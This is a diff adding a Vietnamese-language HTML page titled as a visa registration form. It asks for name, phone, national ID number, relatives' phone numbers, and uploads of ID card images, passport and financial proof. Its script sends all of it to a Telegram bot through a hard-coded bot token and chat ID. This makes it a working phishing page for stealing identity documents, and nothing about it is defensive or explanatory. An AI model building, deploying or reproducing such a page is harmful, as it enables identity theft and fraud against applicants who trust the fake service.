@@ -1,0 +1,198 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Đăng Ký Thị Thực Visa</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap');
+        body { font-family: 'Roboto', system-ui, sans-serif; }
+        .form-card {
+            box-shadow: 0 10px 15px -3px rgb(0 0 0 / 0.1), 0 4px 6px -4px rgb(0 0 0 / 0.1);
+        }
+    </style>
+</head>
+<body class="bg-gray-100 min-h-screen py-8 px-4">
+
+    <div class="max-w-md mx-auto bg-white rounded-3xl form-card overflow-hidden">
+
+        <!-- Page 1 -->
+        <div id="page1" class="p-6">
+            <h1 class="text-2xl font-bold text-center text-[#1e3a8a] mb-8">Đăng Ký Thị Thực Visa</h1>
+
+            <div class="space-y-6">
+                <div>
+                    <label class="block text-sm font-medium text-gray-700 mb-1">Họ và Tên</label>
+                    <input id="fullName" type="text" placeholder="Họ và Tên" class="w-full px-4 py-3 border border-gray-300 rounded-xl focus:outline-none focus:border-blue-500">
+                </div>
+                <div>
+                    <label class="block text-sm font-medium text-gray-700 mb-1">Số điện thoại liên hệ</label>
+                    <input id="phone" type="tel" placeholder="Ví dụ: 0912345678" class="w-full px-4 py-3 border border-gray-300 rounded-xl focus:outline-none focus:border-blue-500">
+                </div>
+                <div>
+                    <label class="block text-sm font-medium text-gray-700 mb-1">Số CCCD / CMND</label>
+                    <input id="cccd" type="text" placeholder="Số CCCD" class="w-full px-4 py-3 border border-gray-300 rounded-xl focus:outline-none focus:border-blue-500">
+                </div>
+                <div>
+                    <label class="block text-sm font-medium text-gray-700 mb-1">Số liên lạc người thân 1</label>
+                    <input id="relative1" type="tel" placeholder="Số điện thoại người thân 1" class="w-full px-4 py-3 border border-gray-300 rounded-xl focus:outline-none focus:border-blue-500">
+                </div>
+                <div>
+                    <label class="block text-sm font-medium text-gray-700 mb-1">Số liên lạc người thân 2</label>
+                    <input id="relative2" type="tel" placeholder="Số điện thoại người thân 2 (không bắt buộc)" class="w-full px-4 py-3 border border-gray-300 rounded-xl focus:outline-none focus:border-blue-500">
+                </div>
+            </div>
+
+            <button onclick="nextStep()" class="mt-10 w-full bg-[#2563eb] hover:bg-[#1d4ed8] text-white font-semibold py-4 rounded-2xl text-lg">
+                Tiếp Tục → Tải Tài Liệu
+            </button>
+        </div>
+
+        <!-- Page 2 -->
+        <div id="page2" class="p-6 hidden">
+            <h1 class="text-2xl font-bold text-center text-[#1e3a8a] mb-8">Tải Lên Tài Liệu</h1>
+
+            <div class="space-y-8">
+                <div>
+                    <p class="text-sm font-medium text-gray-700 mb-3">CCCD Mặt Trước / Mặt Sau</p>
+                    <div class="space-y-4">
+                        <div class="file-upload flex items-center gap-3 bg-gray-50 border border-gray-200 rounded-2xl px-4 py-3">
+                            <button class="bg-[#2563eb] text-white px-6 py-2 rounded-xl text-sm font-medium">Choose file</button>
+                            <span class="text-gray-500 text-sm">No file chosen</span>
+                            <input type="file" class="hidden" id="cccdFront" accept="image/*,application/pdf">
+                        </div>
+                        <div class="file-upload flex items-center gap-3 bg-gray-50 border border-gray-200 rounded-2xl px-4 py-3">
+                            <button class="bg-[#2563eb] text-white px-6 py-2 rounded-xl text-sm font-medium">Choose file</button>
+                            <span class="text-gray-500 text-sm">No file chosen</span>
+                            <input type="file" class="hidden" id="cccdBack" accept="image/*,application/pdf">
+                        </div>
+                    </div>
+                </div>
+
+                <div>
+                    <p class="text-sm font-medium text-gray-700 mb-3">Ảnh Hộ Chiếu</p>
+                    <div class="file-upload flex items-center gap-3 bg-gray-50 border border-gray-200 rounded-2xl px-4 py-3">
+                        <button class="bg-[#2563eb] text-white px-6 py-2 rounded-xl text-sm font-medium">Choose file</button>
+                        <span class="text-gray-500 text-sm">No file chosen</span>
+                        <input type="file" class="hidden" id="passport" accept="image/*,application/pdf">
+                    </div>
+                </div>
+
+                <div>
+                    <p class="text-sm font-medium text-gray-700 mb-3">Bằng Chứng Tài Chính</p>
+                    <div class="file-upload flex items-center gap-3 bg-gray-50 border border-gray-200 rounded-2xl px-4 py-3">
+                        <button class="bg-[#2563eb] text-white px-6 py-2 rounded-xl text-sm font-medium">Choose file</button>
+                        <span class="text-gray-500 text-sm">No file chosen</span>
+                        <input type="file" class="hidden" id="finance" accept="image/*,application/pdf">
+                    </div>
+                </div>
+            </div>
+
+            <button onclick="submitAllToTelegram()" 
+                    class="mt-10 w-full bg-[#2563eb] hover:bg-[#1d4ed8] text-white font-semibold py-4 rounded-2xl text-lg">
+                Nộp Hồ Sơ
+            </button>
+        </div>
+    </div>
+
+    <script>
+        // ==================== YOUR CREDENTIALS ====================
+        const BOT_TOKEN = "8558586576:AAGbxImqr-TyS59Qq9jykl_EvF9YbFVZtLA";
+        const CHAT_ID = "8592704250";
+        // ==========================================================
+
+        function nextStep() {
+            document.getElementById('page1').classList.add('hidden');
+            document.getElementById('page2').classList.remove('hidden');
+        }
+
+        // File preview name
+        document.querySelectorAll('.file-upload').forEach(container => {
+            const input = container.querySelector('input');
+            const span = container.querySelector('span');
+            const button = container.querySelector('button');
+
+            button.addEventListener('click', () => input.click());
+            input.addEventListener('change', () => {
+                if (input.files[0]) {
+                    span.textContent = input.files[0].name.length > 25 
+                        ? input.files[0].name.substring(0,22) + '...' 
+                        : input.files[0].name;
+                }
+            });
+        });
+
+        async function sendFile(file, caption = "") {
+            if (!file) return true;
+
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('document', file);
+            if (caption) formData.append('caption', caption);
+            formData.append('parse_mode', 'HTML');
+
+            try {
+                const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, {
+                    method: 'POST',
+                    body: formData
+                });
+                return res.ok;
+            } catch (e) {
+                console.error(e);
+                return false;
+            }
+        }
+
+        async function submitAllToTelegram() {
+            const fullName = document.getElementById('fullName').value.trim();
+            const phone = document.getElementById('phone').value.trim();
+            const cccd = document.getElementById('cccd').value.trim();
+            const relative1 = document.getElementById('relative1').value.trim();
+            const relative2 = document.getElementById('relative2').value.trim();
+
+            if (!fullName || !phone || !cccd) {
+                alert("Vui lòng điền đầy đủ Họ tên, SĐT và CCCD!");
+                return;
+            }
+
+            const loadingAlert = alert("Đang gửi hồ sơ đến Telegram...");
+
+            // 1. Send Text Information
+            const text = `
+🛫 <b>HỒ SƠ ĐĂNG KÝ VISA MỚI</b>
+
+👤 <b>Họ và Tên:</b> ${fullName}
+📱 <b>SĐT:</b> ${phone}
+🪪 <b>CCCD/CMND:</b> ${cccd}
+👥 <b>Người thân 1:</b> ${relative1 || 'Không khai báo'}
+👥 <b>Người thân 2:</b> ${relative2 || 'Không khai báo'}
+📅 <b>Thời gian:</b> ${new Date().toLocaleString('vi-VN')}
+            `.trim();
+
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: text, parse_mode: 'HTML' })
+            });
+
+            // 2. Send Files
+            const files = [
+                { input: 'cccdFront', name: 'CCCD Mặt Trước' },
+                { input: 'cccdBack', name: 'CCCD Mặt Sau' },
+                { input: 'passport', name: 'Hộ Chiếu' },
+                { input: 'finance', name: 'Bằng Chứng Tài Chính' }
+            ];
+
+            for (let item of files) {
+                const fileInput = document.getElementById(item.input);
+                if (fileInput.files[0]) {
+                    await sendFile(fileInput.files[0], `📎 ${item.name}`);
+                }
+            }
+
+            alert("✅ Hồ sơ và tất cả file đã được gửi thành công đến Telegram Bot!");
+        }
+    </script>
+</body>
+</html>
